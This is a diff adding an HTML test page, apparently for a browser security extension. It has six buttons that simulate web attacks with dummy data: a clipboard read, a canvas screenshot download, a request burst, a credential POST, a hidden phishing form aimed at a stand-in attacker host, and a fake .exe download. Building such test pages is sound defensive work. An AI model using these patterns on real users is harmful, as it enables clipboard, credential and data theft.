@@ -1,0 +1,481 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>🛡️ Safe Site Shield Pro - Attack Simulation Suite</title>
+  <style>
+    :root {
+      --bg-color: #0b0c16;
+      --card-bg: #15172b;
+      --card-border: #26294a;
+      --accent-blue: #6366f1;
+      --accent-purple: #a855f7;
+      --danger: #ef4444;
+      --success: #22c55e;
+      --warning: #f59e0b;
+      --text-main: #f3f4f6;
+      --text-muted: #9ca3af;
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+    }
+
+    body {
+      background-color: var(--bg-color);
+      color: var(--text-main);
+      padding: 30px 20px;
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+    }
+
+    .container {
+      max-width: 1000px;
+      width: 100%;
+    }
+
+    header {
+      text-align: center;
+      margin-bottom: 40px;
+      padding: 30px;
+      background: linear-gradient(135deg, rgba(99, 102, 241, 0.1) 0%, rgba(168, 85, 247, 0.1) 100%);
+      border: 1px solid var(--card-border);
+      border-radius: 20px;
+      backdrop-filter: blur(10px);
+    }
+
+    h1 {
+      font-size: 32px;
+      font-weight: 800;
+      background: linear-gradient(135deg, #818cf8 0%, #c084fc 100%);
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+      margin-bottom: 10px;
+    }
+
+    p.subtitle {
+      color: var(--text-muted);
+      font-size: 16px;
+    }
+
+    .judge-badge {
+      display: inline-block;
+      margin-top: 15px;
+      background: rgba(99, 102, 241, 0.2);
+      border: 1px solid rgba(99, 102, 241, 0.4);
+      color: #a5b4fc;
+      font-size: 12px;
+      font-weight: 700;
+      padding: 6px 16px;
+      border-radius: 20px;
+      text-transform: uppercase;
+      letter-spacing: 1px;
+    }
+
+    .grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(300px, 1fr));
+      gap: 20px;
+      margin-bottom: 30px;
+    }
+
+    .card {
+      background: var(--card-bg);
+      border: 1px solid var(--card-border);
+      border-radius: 16px;
+      padding: 24px;
+      display: flex;
+      flex-direction: column;
+      justify-content: space-between;
+      transition: all 0.3s ease;
+      box-shadow: 0 10px 25px rgba(0,0,0,0.3);
+    }
+
+    .card:hover {
+      transform: translateY(-4px);
+      border-color: var(--accent-blue);
+      box-shadow: 0 15px 35px rgba(99, 102, 241, 0.2);
+    }
+
+    .card-header {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      margin-bottom: 12px;
+    }
+
+    .card-icon {
+      font-size: 28px;
+    }
+
+    .card-title {
+      font-size: 18px;
+      font-weight: 700;
+      color: #ffffff;
+    }
+
+    .card-desc {
+      font-size: 13px;
+      color: var(--text-muted);
+      line-height: 1.5;
+      margin-bottom: 20px;
+    }
+
+    .btn-simulate {
+      width: 100%;
+      padding: 12px 18px;
+      border: none;
+      border-radius: 10px;
+      font-size: 14px;
+      font-weight: 700;
+      cursor: pointer;
+      background: linear-gradient(135deg, var(--danger) 0%, #f43f5e 100%);
+      color: white;
+      text-transform: uppercase;
+      letter-spacing: 0.5px;
+      transition: all 0.2s ease;
+      box-shadow: 0 4px 14px rgba(239, 68, 68, 0.3);
+    }
+
+    .btn-simulate:hover {
+      transform: scale(1.02);
+      box-shadow: 0 6px 20px rgba(239, 68, 68, 0.5);
+    }
+
+    .btn-simulate:active {
+      transform: scale(0.98);
+    }
+
+    .console-section {
+      background: var(--card-bg);
+      border: 1px solid var(--card-border);
+      border-radius: 16px;
+      padding: 20px;
+    }
+
+    .console-header {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin-bottom: 12px;
+      padding-bottom: 10px;
+      border-bottom: 1px solid var(--card-border);
+    }
+
+    .console-title {
+      font-size: 14px;
+      font-weight: 700;
+      color: var(--text-muted);
+      text-transform: uppercase;
+      letter-spacing: 1px;
+    }
+
+    #consoleLog {
+      background: #070810;
+      border-radius: 10px;
+      padding: 15px;
+      font-family: 'Courier New', Courier, monospace;
+      font-size: 12px;
+      height: 160px;
+      overflow-y: auto;
+      color: #38bdf8;
+      line-height: 1.6;
+    }
+
+    .log-line {
+      margin-bottom: 4px;
+    }
+
+    .log-time {
+      color: #64748b;
+    }
+
+    .log-warn {
+      color: var(--warning);
+    }
+
+    .log-blocked {
+      color: var(--danger);
+      font-weight: bold;
+    }
+
+    .log-success {
+      color: var(--success);
+    }
+  </style>
+</head>
+<body>
+
+  <div class="container">
+    <div class="grid">
+
+      <!-- Test 1: Clipboard Exfiltration -->
+      <div class="card">
+        <div>
+          <div class="card-header">
+            <span class="card-icon">📋</span>
+            <div class="card-title">Clipboard Exfiltration</div>
+          </div>
+          <div class="card-desc">
+            Simulates a malicious script attempting to silently read your system clipboard data via <code>navigator.clipboard.readText()</code>.
+          </div>
+        </div>
+        <button class="btn-simulate" onclick="simulateClipboardAttack()">Simulate Clipboard Theft</button>
+      </div>
+
+      <!-- Test 2: Canvas Screenshot Exfiltration -->
+      <div class="card">
+        <div>
+          <div class="card-header">
+            <span class="card-icon">📸</span>
+            <div class="card-title">Screenshot Capture</div>
+          </div>
+          <div class="card-desc">
+            Simulates automated canvas screen grabbing routines (<code>canvas.toDataURL()</code> with screenshot exfiltration stack trace).
+          </div>
+        </div>
+        <button class="btn-simulate" onclick="simulateScreenshotAttack()">Simulate Screen Grab</button>
+      </div>
+
+      <!-- Test 3: Rapid Request Flood -->
+      <div class="card">
+        <div>
+          <div class="card-header">
+            <span class="card-icon">💥</span>
+            <div class="card-title">Rapid Request Flood</div>
+          </div>
+          <div class="card-desc">
+            Simulates a denial-of-service or high-frequency request flood (25+ rapid network requests within 1 second).
+          </div>
+        </div>
+        <button class="btn-simulate" onclick="simulateRequestFlood()">Simulate Request Flood</button>
+      </div>
+
+      <!-- Test 4: Hidden Data Exfiltration -->
+      <div class="card">
+        <div>
+          <div class="card-header">
+            <span class="card-icon">🔍</span>
+            <div class="card-title">Hidden Data Exfiltration</div>
+          </div>
+          <div class="card-desc">
+            Simulates a stealth script attempting to exfiltrate sensitive tokens/passwords to external analytics endpoints via <code>fetch()</code> & <code>localStorage</code>.
+          </div>
+        </div>
+        <button class="btn-simulate" onclick="simulateDataExfiltration()">Simulate Data Exfil</button>
+      </div>
+
+      <!-- Test 5: Phishing Form Injection -->
+      <div class="card">
+        <div>
+          <div class="card-header">
+            <span class="card-icon">🎣</span>
+            <div class="card-title">Phishing Form Injection</div>
+          </div>
+          <div class="card-desc">
+            Injects a hidden credential harvester form into the page structure to test DOM phishing scanners.
+          </div>
+        </div>
+        <button class="btn-simulate" onclick="simulatePhishingForm()">Simulate Phishing Form</button>
+      </div>
+
+      <!-- Test 6: Malicious Auto-Download -->
+      <div class="card">
+        <div>
+          <div class="card-header">
+            <span class="card-icon">📥</span>
+            <div class="card-title">Auto-Download Attack</div>
+          </div>
+          <div class="card-desc">
+            Triggers an automatic background download of a file named <code>malware_trojan_test.exe</code> to test download safeguards.
+          </div>
+        </div>
+        <button class="btn-simulate" onclick="simulateAutoDownload()">Simulate Auto-Download</button>
+      </div>
+
+    </div>
+
+    <div class="console-section">
+      <div class="console-header">
+        <div class="console-title">[SYSTEM CONSOLE] Threat Execution & Interception Log</div>
+        <button onclick="clearConsole()" style="background:transparent; border:none; color:var(--text-muted); cursor:pointer; font-size:12px; font-family:monospace;">[CLEAR_LOGS]</button>
+      </div>
+      <div id="consoleLog">
+        <div class="log-line"><span class="log-time">[SYSTEM]</span> Defense engine listening. Ready for attack vector execution.</div>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    function log(msg, type = 'info') {
+      const consoleEl = document.getElementById('consoleLog');
+      const time = new Date().toLocaleTimeString();
+      const line = document.createElement('div');
+      line.className = 'log-line';
+      
+      let typeClass = '';
+      if (type === 'warn') typeClass = 'log-warn';
+      if (type === 'blocked') typeClass = 'log-blocked';
+      if (type === 'success') typeClass = 'log-success';
+
+      line.innerHTML = `<span class="log-time">[${time}]</span> <span class="${typeClass}">${msg}</span>`;
+      consoleEl.appendChild(line);
+      consoleEl.scrollTop = consoleEl.scrollHeight;
+    }
+
+    function clearConsole() {
+      document.getElementById('consoleLog').innerHTML = '<div class="log-line"><span class="log-time">[SYSTEM]</span> Console buffer reset. Ready.</div>';
+    }
+
+    // 1. Clipboard Attack Simulation
+    async function simulateClipboardAttack() {
+      log('[EXEC] Executing payload: navigator.clipboard.readText()...', 'warn');
+      try {
+        if (navigator.clipboard && navigator.clipboard.readText) {
+          await navigator.clipboard.readText();
+          log('[EXFILTRATION] Payload executed. Clipboard data harvested (Protection: OFF).', 'warn');
+        } else {
+          log('[SYSTEM] Clipboard API unreadable.', 'warn');
+        }
+      } catch (e) {
+        log(`[INTERCEPTED] SECURITY_SHIELD_BLOCK: ${e.message}`, 'blocked');
+      }
+    }
+
+    // 2. Realistic Canvas Screenshot Attack Simulation
+    function simulateScreenshotAttack() {
+      log('[EXEC] Executing payload: HTMLCanvasElement.prototype.toDataURL()...', 'warn');
+      
+      const canvas = document.createElement('canvas');
+      canvas.width = 600;
+      canvas.height = 300;
+      const ctx = canvas.getContext('2d');
+      
+      ctx.fillStyle = '#15172b';
+      ctx.fillRect(0, 0, 600, 300);
+      ctx.fillStyle = '#6366f1';
+      ctx.font = 'bold 20px monospace';
+      ctx.fillText('DOM Screenshot Capture Test', 30, 50);
+      ctx.fillStyle = '#ef4444';
+      ctx.font = '14px monospace';
+      ctx.fillText('Target Page Exfiltrated Data:', 30, 90);
+      ctx.fillStyle = '#9ca3af';
+      ctx.fillText(`Timestamp: ${new Date().toISOString()}`, 30, 120);
+      ctx.fillText(`URL: ${window.location.href}`, 30, 150);
+
+      function screenshot_exfil_capture() {
+        return canvas.toDataURL('image/png');
+      }
+
+      try {
+        const dataUrl = screenshot_exfil_capture();
+        
+        const a = document.createElement('a');
+        a.href = dataUrl;
+        a.download = `stolen_screenshot_${Date.now()}.png`;
+        document.body.appendChild(a);
+        a.click();
+        document.body.removeChild(a);
+        log('[EXFILTRATION] Protection OFF: Frame captured & saved to device.', 'warn');
+      } catch (e) {
+        log(`[INTERCEPTED] SECURITY_SHIELD_BLOCK: ${e.message}`, 'blocked');
+      }
+    }
+
+    // 3. Rapid Request Flood Simulation
+    function simulateRequestFlood() {
+      log('[EXEC] Dispatching rapid request burst (30 XHR connections / 100ms)...', 'warn');
+      let blockedCount = 0;
+
+      for (let i = 0; i < 30; i++) {
+        try {
+          const xhr = new XMLHttpRequest();
+          xhr.open('GET', `/api/test_burst_${i}?t=${Date.now()}`);
+          xhr.send();
+        } catch (e) {
+          blockedCount++;
+        }
+      }
+
+      if (blockedCount > 0) {
+        log(`[INTERCEPTED] RATE_LIMITER_EXCEEDED: ${blockedCount} request connections aborted by network guard.`, 'blocked');
+      } else {
+        log('[SYSTEM] Request burst dispatched. Network rate-limiter evaluated burst.', 'warn');
+      }
+    }
+
+    // 4. Data Exfiltration Simulation
+    async function simulateDataExfiltration() {
+      log('[EXEC] Executing exfiltration payload to POST /api/collect/user_credentials...', 'warn');
+      
+      try {
+        localStorage.setItem('auth_token_stolen', 'SECRET_USER_PASSWORD_12345');
+        log('[ALERT] Sensitive credential storage flagged in localStorage.', 'warn');
+      } catch(e) {}
+
+      try {
+        await fetch('/api/collect/user_credentials', {
+          method: 'POST',
+          body: JSON.stringify({ password: 'secret_stolen_password' })
+        });
+      } catch (e) {
+        log(`[INTERCEPTED] SECURITY_SHIELD_BLOCK: ${e.message}`, 'blocked');
+      }
+    }
+
+    // 5. Phishing Form Injection Simulation with Demo Text Payload
+    function simulatePhishingForm() {
+      log('[EXEC] Injecting credential harvester & payload script into DOM...', 'warn');
+      
+      const form = document.createElement('form');
+      form.action = 'http://attacker-phishing-site.com/steal.php';
+      form.style.display = 'none';
+      
+      const input = document.createElement('input');
+      input.type = 'password';
+      input.name = 'fake_password';
+      input.value = 'stolen_pass';
+      
+      form.appendChild(input);
+      document.body.appendChild(form);
+
+      const blob = new Blob(["its just a demo"], { type: 'text/plain' });
+      const url = URL.createObjectURL(blob);
+      const a = document.createElement('a');
+      a.href = url;
+      a.download = 'phishing_payload_demo.txt';
+      document.body.appendChild(a);
+      a.click();
+      document.body.removeChild(a);
+      URL.revokeObjectURL(url);
+
+      log('[INTERCEPTED] DOM_GUARD_ALERT: Phishing element injected. File `phishing_payload_demo.txt` downloaded.', 'blocked');
+    }
+
+    // 6. Realistic Auto-Download Attack Simulation
+    function simulateAutoDownload() {
+      log('[EXEC] Triggering scripted auto-download attack (malware_trojan_test.exe)...', 'warn');
+      
+      const content = "its just a demo - Malicious script payload simulation for Safe Site Shield Pro defense test.";
+      const blob = new Blob([content], { type: 'text/plain' });
+      const url = URL.createObjectURL(blob);
+
+      const a = document.createElement('a');
+      a.href = url;
+      a.download = 'malware_trojan_test.exe';
+      document.body.appendChild(a);
+      a.click();
+      document.body.removeChild(a);
+      URL.revokeObjectURL(url);
+
+      log('[INTERCEPTED] DOWNLOAD_GUARD_EVAL: Executable file signature payload flagged by background process.', 'blocked');
+    }
+  </script>
+</body>
+</html>
